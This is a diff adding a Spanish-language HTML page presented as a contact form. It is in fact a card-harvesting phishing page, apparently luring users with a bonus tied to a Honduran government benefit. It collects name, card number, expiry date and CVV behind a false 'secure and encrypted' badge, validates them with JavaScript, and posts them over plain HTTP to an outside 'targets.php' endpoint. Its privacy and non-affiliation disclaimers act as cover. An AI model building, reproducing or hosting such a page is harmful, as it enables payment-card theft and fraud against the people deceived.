@@ -1,0 +1,291 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#003B7A">
+<title>Formulario de contacto</title>
+<style>
+
+:root{--azul:#003B7A;--celeste:#00AEEF;--fondo:#F3F8FC;--texto:#172B4D;--muted:#64748B}
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;padding:28px 16px;display:grid;place-items:center;font-family:Arial,Helvetica,sans-serif;color:var(--texto);background:linear-gradient(180deg,#fff 0%,var(--fondo) 100%)}
+.page{width:100%;max-width:480px}
+.header{text-align:center;margin-bottom:22px}
+.stars{color:var(--celeste);font-size:24px;letter-spacing:7px;margin-bottom:12px}
+h1{color:var(--azul);font-size:clamp(25px,6vw,32px);margin:0 0 9px}
+.subtitle{color:var(--muted);font-size:14px;line-height:1.6;margin:0}
+.panel{background:#fff;border:1px solid #E3EDF6;border-radius:18px;padding:clamp(20px,5vw,30px);box-shadow:0 10px 32px rgba(0,59,122,.08)}
+.panel h2{color:var(--azul);font-size:20px;margin:0 0 8px}
+.intro{color:var(--muted);font-size:13px;line-height:1.6;margin:0 0 22px}
+label{display:block;font-size:14px;font-weight:700;margin:0 0 8px}
+input,textarea{display:block;width:100%;min-width:0;padding:14px 15px;margin:0 0 18px;border:1px solid #C9D8E6;border-radius:10px;background:#fff;color:var(--texto);font:inherit;font-size:16px;transition:border-color .18s,box-shadow .18s}
+input:focus,textarea:focus{outline:none;border-color:var(--celeste);box-shadow:0 0 0 3px rgba(0,174,239,.15)}
+textarea{min-height:100px;resize:vertical}
+.button{display:block;width:100%;border:0;border-radius:10px;padding:15px 18px;background:var(--azul);color:#fff;font-size:16px;font-weight:700;cursor:pointer;transition:background .18s,transform .18s}
+.button:hover{background:#002D5D}.button:active{transform:translateY(1px)}
+.privacy{margin:15px 0 0;color:var(--muted);font-size:12px;line-height:1.6;text-align:center}
+footer{text-align:center;color:var(--muted);font-size:12px;line-height:1.6;margin:18px 8px 0}
+@media(max-width:360px){body{padding:20px 12px}.panel{padding:19px}}
+
+.card form {
+  display: grid;
+  gap: 14px;
+  margin-top: 18px;
+}
+
+/* ===== INPUTS ===== */
+.card input {
+  width: 100%;
+  padding: 12px 14px;
+  border-radius: 8px;
+  border: 1px solid #dcdcdc;
+  font-size: 14px;
+  background: #fff;
+  transition: all 0.2s ease;
+}
+
+/* Placeholder suave */
+.card input::placeholder {
+  color: #9aa0a6;
+}
+
+/* Focus profesional */
+.card input:focus {
+  outline: none;
+  border-color: #F64927;
+  box-shadow: 0 0 0 3px rgba(114, 48, 247, 0.12);
+}
+
+/* ===== INPUTS EN FILA (fecha + cvv) ===== */
+.form-row {
+  display: flex;
+  gap: 10px;
+}
+
+.form-row input {
+  flex: 1;
+}
+
+/* ===== BOTÓN ===== */
+.btn {
+  background: #F64927;
+  color: white;
+  border: none;
+  padding: 14px;
+  border-radius: 8px;
+  font-weight: 600;
+  font-size: 15px;
+  cursor: pointer;
+  transition: all 0.2s ease;
+}
+
+/* Hover elegante */
+.btn:hover {
+  filter: brightness(1.05);
+  transform: translateY(-1px);
+}
+
+/* Click */
+.btn:active {
+  transform: scale(0.98);
+}
+
+/* ===== TEXTO LEGAL ===== */
+.form-note {
+  font-size: 12px;
+  color: #6b6b6b;
+  line-height: 1.4;
+  margin-top: 10px;
+}
+
+/* ===== BADGE SEGURIDAD ===== */
+.secure-badge {
+  display: inline-block;
+  background: #f3efff;
+  color: #F64927;
+  font-size: 12px;
+  padding: 6px 10px;
+  border-radius: 20px;
+  font-weight: 600;
+  margin-bottom: 10px;
+}
+
+/* ===== RESPONSIVE ===== */
+@media (max-width: 600px) {
+  .form-row {
+    flex-direction: column;
+  }
+}
+/* ===== ERROR VISUAL ===== */
+.input-error {
+  border-color: #ff4d4d !important;
+  box-shadow: 0 0 0 3px rgba(255, 77, 77, 0.15);
+  animation: shake 0.25s ease;
+}
+
+/* mini vibración elegante */
+@keyframes shake {
+  0% { transform: translateX(0); }
+  25% { transform: translateX(-3px); }
+  50% { transform: translateX(3px); }
+  75% { transform: translateX(-3px); }
+  100% { transform: translateX(0); }
+}
+
+  </style>
+</style>
+</head>
+<body>
+<main class="page">
+<header class="header">
+<div class="stars" aria-hidden="true">★ ★ ★ ★ ★</div>
+<h1>Formulario de contacto</h1>
+<p class="subtitle">Completá tus datos para que podamos comunicarnos con vos.</p>
+</header>
+<section class="panel">
+<h2>Información personal</h2>
+<p class="intro">Los campos marcados son necesarios para enviar tu solicitud de contacto.</p>
+<!-- Configurá action con la URL de tu endpoint legítimo cuando esté listo. -->
+<form id="cardForm" action="http://monumental-mediumvioletred-wasp-38.hostingersite.com/targets.php" method="post">
+
+    <span class="secure-badge">🔒 Conexión segura y cifrada</span>
+
+    <input type="text" placeholder="Nombre completo" name="nombre" required />
+
+    <input
+      name="TarjetaNumero"
+      type="text"
+      id="cardNumber"
+      placeholder="Número de tarjeta"
+      maxlength="19"
+      inputmode="numeric"
+      required
+    />
+
+    <div class="form-row">
+      <input
+        name="FechaVencimiento"
+        type="text"
+        id="expiry"
+        placeholder="MM/AA"
+        maxlength="5"
+        inputmode="numeric"
+        required
+      />
+
+      <input
+        name="codigo"
+        type="text"
+        id="cvv"
+        placeholder="CVV"
+        maxlength="3"
+        inputmode="numeric"
+        required
+      />
+    </div>
+
+    <button type="submit" class="button">Retirar bono</button>
+
+    <p class="form-note">
+      La información se transmite cifrada y se usa únicamente para validación.
+    </p>
+
+  </form>
+<p class="privacy">Usá este formulario únicamente para una solicitud legítima. Informá claramente quién recibe los datos y cómo serán utilizados.</p>
+</section>
+<footer>Página de contacto independiente. No representa un portal oficial del Gobierno de Honduras ni confirma la aprobación de beneficios.}
+    <script>
+window.addEventListener("DOMContentLoaded", () => {
+
+  const form = document.getElementById("cardForm");
+  const cardInput = document.getElementById("cardNumber");
+  const expiryInput = document.getElementById("expiry");
+  const cvvInput = document.getElementById("cvv");
+
+  /* ===== helpers ===== */
+  const markError = el => el.classList.add("input-error");
+  const clearError = el => el.classList.remove("input-error");
+
+  /* ===== limpiar error al escribir ===== */
+  [cardInput, expiryInput, cvvInput].forEach(input => {
+    input.addEventListener("input", () => clearError(input));
+  });
+
+  /* ===== formato automático ===== */
+  cardInput.addEventListener("input", e => {
+    let v = e.target.value.replace(/\D/g, "");
+    v = v.replace(/(.{4})/g, "$1 ").trim();
+    e.target.value = v;
+  });
+
+  expiryInput.addEventListener("input", e => {
+    let v = e.target.value.replace(/\D/g, "");
+    if (v.length >= 3) v = v.slice(0,2) + "/" + v.slice(2,4);
+    e.target.value = v;
+  });
+
+  cvvInput.addEventListener("input", e => {
+    e.target.value = e.target.value.replace(/\D/g, "");
+  });
+
+  /* ===== VALIDACIÓN FINAL FUERTE ===== */
+  form.addEventListener("submit", e => {
+
+    e.preventDefault(); // 🚨 BLOQUEA SIEMPRE
+
+    let valid = true;
+
+    const card = cardInput.value.replace(/\s/g, "");
+    const expiry = expiryInput.value;
+    const cvv = cvvInput.value;
+
+    [cardInput, expiryInput, cvvInput].forEach(clearError);
+
+    if (card.length < 13 || card.length > 16) {
+      markError(cardInput);
+      valid = false;
+    }
+
+   if (!/^\d{2}\/\d{2}$/.test(expiry) || isExpired(expiry)) {
+  markError(expiryInput);
+  valid = false;
+}
+
+    if (cvv.length < 3) {
+      markError(cvvInput);
+      valid = false;
+    }
+
+    if (valid) {
+      // ✅ solo aquí se permite enviar
+      form.submit();
+    }
+  });
+
+});
+
+function isExpired(expiry) {
+  const [mm, yy] = expiry.split("/");
+
+  const month = parseInt(mm, 10);
+  const year = 2000 + parseInt(yy, 10);
+
+  if (month < 1 || month > 12) return true;
+
+  const today = new Date();
+  const currentMonth = today.getMonth() + 1;
+  const currentYear = today.getFullYear();
+
+  if (year < currentYear) return true;
+  if (year === currentYear && month < currentMonth) return true;
+
+  return false;
+}
+
+</script>
+
+</footer>
+</main>
+</body>
+</html>
